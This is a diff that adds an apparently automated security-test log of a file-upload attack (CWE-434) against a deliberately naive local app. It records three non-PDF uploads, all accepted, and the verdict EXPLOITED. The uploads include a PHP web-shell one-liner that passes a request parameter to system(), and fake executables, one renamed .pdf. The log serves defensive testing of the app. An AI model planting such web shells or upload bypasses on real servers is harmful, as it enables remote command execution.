@@ -1,0 +1,91 @@
+attack: A-UPLOAD (V3/CWE-434)
+target: naive http://localhost:3001
+run: 2026-12-03T19:33:06.169Z id 4a5518
+expected: EXPLOITED
+observed: 201, 201, 201
+verdict: EXPLOITED
+note: 3 of 3 non-PDF files stored (php, exe, exe renamed .pdf)
+
+--- setup: alice creates a fixture project ---
+REQUEST  POST http://localhost:3001/api/v1/projects
+  Authorization: Bearer eyJhbG...tNs3AA
+  Content-Type: application/json
+  Content-Length: 174
+  body: {"title":"PA4 fixture upload 4a5518","description":"PA4 DAST fixture","members":[{"name":"Mia Chen","email":"mchen@pp.example.edu","role":"student"}],"unit_ids":["lab-sail"]}
+RESPONSE 201 (6 ms, 541 bytes)
+  content-type: application/json; charset=utf-8
+  content-length: 541
+  x-powered-by: Express
+  body: {"id":"f1f72ffc-6f2c-4ecb-81c2-4430a874cf6e","title":"PA4 fixture upload 4a5518","description":"PA4 DAST fixture","created_at":"2026-12-03T19:33:06.099Z","updated_at":"2026-12-03T19:33:06.099Z","revision_version":1,"artifact_counts":{"manuscripts":0,"videos":0,"repositories":0},"members":[{"id":"64e856c2-988d-45c5-b3b3-56fbfde65225","name":"Mia Chen","email":"mchen@pp.example.edu","role":"student"}],"academic_units":[{"id":"lab-sail","unit_type":"lab","code":null,"name":"Secure AI Lab","department":"CS","term":null,"program_id":null}]}
+
+--- setup: alice adds a manuscript record ---
+REQUEST  POST http://localhost:3001/api/v1/projects/f1f72ffc-6f2c-4ecb-81c2-4430a874cf6e/artifacts/manuscripts
+  Authorization: Bearer eyJhbG...tNs3AA
+  Content-Type: application/json
+  Content-Length: 33
+  body: {"title":"PA4 manuscript 4a5518"}
+RESPONSE 201 (4 ms, 394 bytes)
+  content-type: application/json; charset=utf-8
+  content-length: 394
+  x-powered-by: Express
+  body: {"id":"31d77f3e-e043-4c2f-8487-0dda72e96c1b","project_id":"f1f72ffc-6f2c-4ecb-81c2-4430a874cf6e","artifact_type":"manuscripts","created_at":"2026-12-03T19:33:06.105Z","updated_at":"2026-12-03T19:33:06.105Z","title":"PA4 manuscript 4a5518","abstract":"","authors":[],"keywords":[],"year":null,"publisher":null,"has_file":false,"original_file_name":null,"file_size_bytes":null,"file_sha256":null}
+
+--- attack: member uploads shell.php ---
+REQUEST  POST http://localhost:3001/api/v1/projects/f1f72ffc-6f2c-4ecb-81c2-4430a874cf6e/artifacts/manuscripts/31d77f3e-e043-4c2f-8487-0dda72e96c1b/file
+  Authorization: Bearer eyJhbG...tNs3AA
+  Content-Type: multipart/form-data
+  body: form field "file": filename="shell.php", 50 bytes, sha256 43122bb9986b139d008b4cd069ab29dd776559df51b22c463698351925eedf4f
+first bytes: "<?php system($_GET['c']); // harmless test string\n"
+RESPONSE 201 (29 ms, 460 bytes)
+  content-type: application/json; charset=utf-8
+  content-length: 460
+  x-powered-by: Express
+  body: {"id":"31d77f3e-e043-4c2f-8487-0dda72e96c1b","project_id":"f1f72ffc-6f2c-4ecb-81c2-4430a874cf6e","artifact_type":"manuscripts","created_at":"2026-12-03T19:33:06.105Z","updated_at":"2026-12-03T19:33:06.114Z","title":"PA4 manuscript 4a5518","abstract":"","authors":[],"keywords":[],"year":null,"publisher":null,"has_file":true,"original_file_name":"shell.php","file_size_bytes":50,"file_sha256":"43122bb9986b139d008b4cd069ab29dd776559df51b22c463698351925eedf4f"}
+
+--- setup: alice adds a manuscript record ---
+REQUEST  POST http://localhost:3001/api/v1/projects/f1f72ffc-6f2c-4ecb-81c2-4430a874cf6e/artifacts/manuscripts
+  Authorization: Bearer eyJhbG...tNs3AA
+  Content-Type: application/json
+  Content-Length: 33
+  body: {"title":"PA4 manuscript 4a5518"}
+RESPONSE 201 (4 ms, 394 bytes)
+  content-type: application/json; charset=utf-8
+  content-length: 394
+  x-powered-by: Express
+  body: {"id":"76ef1ebb-58ee-426d-acf5-7856ddb18c47","project_id":"f1f72ffc-6f2c-4ecb-81c2-4430a874cf6e","artifact_type":"manuscripts","created_at":"2026-12-03T19:33:06.139Z","updated_at":"2026-12-03T19:33:06.139Z","title":"PA4 manuscript 4a5518","abstract":"","authors":[],"keywords":[],"year":null,"publisher":null,"has_file":false,"original_file_name":null,"file_size_bytes":null,"file_sha256":null}
+
+--- attack: member uploads tool.exe ---
+REQUEST  POST http://localhost:3001/api/v1/projects/f1f72ffc-6f2c-4ecb-81c2-4430a874cf6e/artifacts/manuscripts/76ef1ebb-58ee-426d-acf5-7856ddb18c47/file
+  Authorization: Bearer eyJhbG...tNs3AA
+  Content-Type: multipart/form-data
+  body: form field "file": filename="tool.exe", 30 bytes, sha256 4f3e45eb242a8d545d3750da846b260d60133bbfb4d1319faec2ff047f8d6b38
+first bytes: "MZ\u0000PA4 fake executable header"
+RESPONSE 201 (7 ms, 459 bytes)
+  content-type: application/json; charset=utf-8
+  content-length: 459
+  x-powered-by: Express
+  body: {"id":"76ef1ebb-58ee-426d-acf5-7856ddb18c47","project_id":"f1f72ffc-6f2c-4ecb-81c2-4430a874cf6e","artifact_type":"manuscripts","created_at":"2026-12-03T19:33:06.139Z","updated_at":"2026-12-03T19:33:06.145Z","title":"PA4 manuscript 4a5518","abstract":"","authors":[],"keywords":[],"year":null,"publisher":null,"has_file":true,"original_file_name":"tool.exe","file_size_bytes":30,"file_sha256":"4f3e45eb242a8d545d3750da846b260d60133bbfb4d1319faec2ff047f8d6b38"}
+
+--- setup: alice adds a manuscript record ---
+REQUEST  POST http://localhost:3001/api/v1/projects/f1f72ffc-6f2c-4ecb-81c2-4430a874cf6e/artifacts/manuscripts
+  Authorization: Bearer eyJhbG...tNs3AA
+  Content-Type: application/json
+  Content-Length: 33
+  body: {"title":"PA4 manuscript 4a5518"}
+RESPONSE 201 (4 ms, 394 bytes)
+  content-type: application/json; charset=utf-8
+  content-length: 394
+  x-powered-by: Express
+  body: {"id":"b5293db3-822d-49a8-93d3-6518706e3dc9","project_id":"f1f72ffc-6f2c-4ecb-81c2-4430a874cf6e","artifact_type":"manuscripts","created_at":"2026-12-03T19:33:06.151Z","updated_at":"2026-12-03T19:33:06.151Z","title":"PA4 manuscript 4a5518","abstract":"","authors":[],"keywords":[],"year":null,"publisher":null,"has_file":false,"original_file_name":null,"file_size_bytes":null,"file_sha256":null}
+
+--- attack: member uploads renamed.pdf ---
+REQUEST  POST http://localhost:3001/api/v1/projects/f1f72ffc-6f2c-4ecb-81c2-4430a874cf6e/artifacts/manuscripts/b5293db3-822d-49a8-93d3-6518706e3dc9/file
+  Authorization: Bearer eyJhbG...tNs3AA
+  Content-Type: multipart/form-data
+  body: form field "file": filename="renamed.pdf", 34 bytes, sha256 c250929434f43c4b2fe91a1a83a8e025daa8d12f3d92441bdb1ca346c2be9ef5
+first bytes: "MZ\u0000PA4 exe bytes with a .pdf name"
+RESPONSE 201 (7 ms, 462 bytes)
+  content-type: application/json; charset=utf-8
+  content-length: 462
+  x-powered-by: Express
+  body: {"id":"b5293db3-822d-49a8-93d3-6518706e3dc9","project_id":"f1f72ffc-6f2c-4ecb-81c2-4430a874cf6e","artifact_type":"manuscripts","created_at":"2026-12-03T19:33:06.151Z","updated_at":"2026-12-03T19:33:06.158Z","title":"PA4 manuscript 4a5518","abstract":"","authors":[],"keywords":[],"year":null,"publisher":null,"has_file":true,"original_file_name":"renamed.pdf","file_size_bytes":34,"file_sha256":"c250929434f43c4b2fe91a1a83a8e025daa8d12f3d92441bdb1ca346c2be9ef5"}
